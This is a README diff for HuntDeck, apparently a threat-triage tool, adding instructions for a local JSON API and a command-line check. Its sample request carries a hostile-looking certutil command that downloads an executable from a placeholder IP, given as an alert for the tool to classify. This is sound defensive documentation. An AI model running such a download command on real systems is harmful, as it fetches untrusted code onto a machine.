@@ -36,6 +36,28 @@ https://cybrintl.github.io/huntdeck/triage/#c={{value}}
 
 These two follow the vendors' documentation. They have not been tried on a live Splunk or Elastic system yet. If one needs a change, please [open an issue](https://github.com/cybrintl/huntdeck/issues).
 
+## An API, for playbooks and closed networks
+
+Run HuntDeck on your own machine. It needs [Node 22](https://nodejs.org/) and no internet connection. Download the [latest release](https://github.com/cybrintl/huntdeck/releases/latest), unzip it and start it:
+
+```text
+node huntdeck.mjs serve
+```
+
+It has the same pages, and an API that answers with JSON:
+
+```text
+curl -H "content-type: application/json" -d '{"alert": "certutil -urlcache -f http://203.0.113.7/a.exe a.exe"}' http://127.0.0.1:8080/api/triage
+```
+
+Send a command, the text of an event, or a whole export as `alert`. The answer has a `level` of `serious`, `check`, `unknown` or `normal`, the reasons, the reports, the matching rules and a finished `note` for the ticket. The API has no sign-in, so keep it on your own machine or behind your own proxy.
+
+For a script, the same check works without a server. Exit code 3 means serious:
+
+```text
+node huntdeck.mjs triage --json export.csv
+```
+
 ## What happens to the command
 
 Everything after the `#` stays in your browser. Browsers do not send that part of an address to the server, and the page does its work on your computer. The address does stay in your browser history.
